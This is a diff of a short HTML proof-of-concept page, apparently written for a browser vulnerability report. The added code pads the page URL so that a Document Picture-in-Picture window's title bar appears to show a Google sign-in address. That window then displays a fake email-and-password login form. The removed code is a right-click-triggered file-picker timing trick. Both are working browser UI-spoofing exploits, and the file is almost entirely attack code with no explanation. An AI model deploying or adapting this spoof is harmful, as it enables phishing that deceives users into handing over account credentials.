@@ -1,44 +1,30 @@
 <!doctype html>
-<html>
-<head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>PoC</title>
+<title>Document PiP top bar</title>
 <style>
-body {
-  margin: 0;
-  height: 100vh;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  background: rgb(255, 255, 255);
-  font-family: Arial, sans-serif;
-}
-.tombol {
-  display: inline-block;
-  padding: 14px 24px;
-  background: rgb(24, 119, 242);
-  color: rgb(255, 255, 255);
-  text-decoration: none;
-  border-radius: 10px;
-  font-size: 16px;
-  font-weight: 600;
-  text-align: center;
-  user-select: none;
-}
+  body { font: 14px system-ui; margin: 24px; }
+  code { word-break: break-all; }
+  button { font-size: 16px; padding: 8px 16px; }
 </style>
-</head>
-<body>
-<a class="tombol" href="https://google.com">Hold This Button - Open In New Window</a>
+
+<p>Page URL: <code id="url"></code></p>
+<button id="go">Open Picture-in-Picture</button>
 
 <script>
-document.oncontextmenu = function () {
-  setTimeout(function () {
-    if (typeof window.showOpenFilePicker === "function") {
-      window.showOpenFilePicker.call(window).catch(function () {});
-    }
-  }, 2800);
-};
+const TAIL = "accounts.google.com/ServiceLogin/identifier?hl=en&dsh=S1";
+
+if (!location.search) {
+  location.replace(location.pathname + "?x=" + "a".repeat(140) + "/" + TAIL);
+} else {
+  document.getElementById("url").textContent = location.href;
+
+  document.getElementById("go").addEventListener("click", async () => {
+    const w = await documentPictureInPicture.requestWindow({width: 420, height: 260});
+    w.document.body.style.cssText = "font: 15px system-ui; margin: 0; padding: 18px;";
+    w.document.body.innerHTML =
+      "<h3>Sign in to continue</h3>" +
+      "<input placeholder='Email'><br><br>" +
+      "<input type='password' placeholder='Password'>";
+  });
+}
 </script>
-</body>
-</html>
